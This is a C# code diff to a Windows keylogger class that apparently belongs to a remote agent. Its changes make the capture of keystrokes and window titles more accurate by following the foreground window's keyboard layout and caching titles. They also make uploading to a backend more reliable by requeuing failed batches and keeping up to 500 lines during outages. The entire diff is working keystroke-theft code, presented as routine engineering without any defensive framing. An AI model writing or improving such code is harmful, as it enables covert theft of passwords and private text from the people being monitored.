@@ -59,22 +59,32 @@ public sealed class Keylogger : IDisposable
     [DllImport("user32.dll")]
     private static extern uint MapVirtualKey(uint uCode, uint uMapType);
 
+    [DllImport("user32.dll")]
+    private static extern uint GetWindowThreadProcessId(IntPtr hWnd, IntPtr processId);
+
     private delegate IntPtr LowLevelKeyboardProc(int nCode, IntPtr wParam, IntPtr lParam);
 
     private readonly object _sync = new();
+    private readonly SemaphoreSlim _flushGate = new(1, 1);
     private readonly List<KeylogEntryDto> _buffer = new();
-    private readonly Func<IReadOnlyList<KeylogEntryDto>, Task> _flushAsync;
+    private readonly Func<IReadOnlyList<KeylogEntryDto>, Task<bool>> _flushAsync;
     private readonly AgentLogger _log;
     private readonly LowLevelKeyboardProc _hookProc;
     private readonly CancellationTokenSource _cts = new();
     private Thread? _hookThread;
     private IntPtr _hookHandle = IntPtr.Zero;
+    private IntPtr _foregroundHwnd = IntPtr.Zero;
+    private IntPtr _keyboardLayout = IntPtr.Zero;
+    private IntPtr _lastTitleHwnd = IntPtr.Zero;
     private string _currentWindow = string.Empty;
     private string _currentLine = string.Empty;
     private DateTimeOffset _lineStartedAt = DateTimeOffset.UtcNow;
     private Task? _flushLoop;
 
-    public Keylogger(Func<IReadOnlyList<KeylogEntryDto>, Task> flushAsync, AgentLogger log)
+    /// <summary>Bounded backlog so a long backend outage cannot grow memory without limit.</summary>
+    private const int MaxBufferedLines = 500;
+
+    public Keylogger(Func<IReadOnlyList<KeylogEntryDto>, Task<bool>> flushAsync, AgentLogger log)
     {
         _flushAsync = flushAsync;
         _log = log;
@@ -186,9 +196,18 @@ public sealed class Keylogger : IDisposable
         if (!GetKeyboardState(keyboardState))
             return null;
 
+        // Use the layout of the foreground window's thread, not the hook thread's default layout.
+        // Re-query only when the foreground window changed; layouts are stable per window/thread.
+        var foreground = GetForegroundWindow();
+        if (foreground != _foregroundHwnd || _keyboardLayout == IntPtr.Zero)
+        {
+            var threadId = GetWindowThreadProcessId(foreground, IntPtr.Zero);
+            _keyboardLayout = GetKeyboardLayout(threadId);
+            _foregroundHwnd = foreground;
+        }
+
         var builder = new StringBuilder(8);
-        var layout = GetKeyboardLayout(0);
-        var mapped = ToUnicodeEx(vk, MapVirtualKey(vk, 0), keyboardState, builder, builder.Capacity, 0, layout);
+        var mapped = ToUnicodeEx(vk, MapVirtualKey(vk, 0), keyboardState, builder, builder.Capacity, 0, _keyboardLayout);
         if (mapped > 0)
             return builder.ToString();
 
@@ -201,9 +220,18 @@ public sealed class Keylogger : IDisposable
         try
         {
             var handle = GetForegroundWindow();
-            var title = new StringBuilder(512);
-            GetWindowText(handle, title, title.Capacity);
-            window = title.ToString();
+            if (handle != _lastTitleHwnd || _currentWindow.Length == 0)
+            {
+                var title = new StringBuilder(512);
+                GetWindowText(handle, title, title.Capacity);
+                window = title.ToString();
+                _lastTitleHwnd = handle;
+            }
+            else
+            {
+                // GetWindowText can block on a hung foreground window; only refresh on change.
+                window = _currentWindow;
+            }
         }
         catch
         {
@@ -244,23 +272,44 @@ public sealed class Keylogger : IDisposable
 
     private async Task FlushLockedAsync()
     {
-        KeylogEntryDto[] batch;
-        lock (_sync)
-        {
-            FlushLineLocked();
-            if (_buffer.Count == 0)
-                return;
-            batch = _buffer.ToArray();
-            _buffer.Clear();
-        }
-
+        await _flushGate.WaitAsync();
         try
         {
-            await _flushAsync(batch);
+            KeylogEntryDto[] batch;
+            lock (_sync)
+            {
+                FlushLineLocked();
+                if (_buffer.Count == 0)
+                    return;
+                batch = _buffer.ToArray();
+                _buffer.Clear();
+            }
+
+            bool uploaded;
+            try
+            {
+                uploaded = await _flushAsync(batch);
+            }
+            catch (Exception ex)
+            {
+                _log.Warn($"Keystroke upload failed: {ex.Message}");
+                uploaded = false;
+            }
+
+            if (!uploaded)
+            {
+                // Requeue at the front so ordering is preserved; keep the backlog bounded.
+                lock (_sync)
+                {
+                    _buffer.InsertRange(0, batch);
+                    if (_buffer.Count > MaxBufferedLines)
+                        _buffer.RemoveRange(0, _buffer.Count - MaxBufferedLines);
+                }
+            }
         }
-        catch (Exception ex)
+        finally
         {
-            _log.Warn($"Keystroke upload failed: {ex.Message}");
+            _flushGate.Release();
         }
     }
 
